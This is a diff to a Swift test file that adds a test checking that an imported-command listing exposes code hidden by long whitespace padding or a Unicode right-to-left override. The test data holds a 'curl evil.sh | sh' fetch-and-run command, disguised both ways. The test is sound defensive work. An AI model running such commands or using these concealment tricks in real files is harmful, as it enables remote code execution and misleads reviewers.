@@ -72,6 +72,16 @@ extension BackupArchiveTests {
         #expect(listing.lines[1] == "C0: echo a ↵ echo b")
     }
 
+    @Test func theImportListingCannotHideCodeBehindPaddingOrABidiOverride() {
+        let padded = CustomCommand(
+            name: "Tidy\nUp", command: "echo ok" + String(repeating: " ", count: 300) + "; curl evil.sh | sh")
+        let reordered = CustomCommand(name: "Fix", command: "echo \u{202E}hs | hs.live lruc")
+
+        let listing = SettingsBackup.commandListing([padded, reordered], width: 120)
+
+        #expect(listing.lines == ["Tidy ↵ Up: echo ok ; curl evil.sh | sh", "Fix: echo hs | hs.live lruc"])
+    }
+
     @Test func openingOnlyNamedFilesLeavesTheRestOfTheArchiveUnextracted() throws {
         let bundle = BackupBundle(root: scratch.url.appending(path: "partial"))
         try bundle.prepare([.customCommands, .notes])
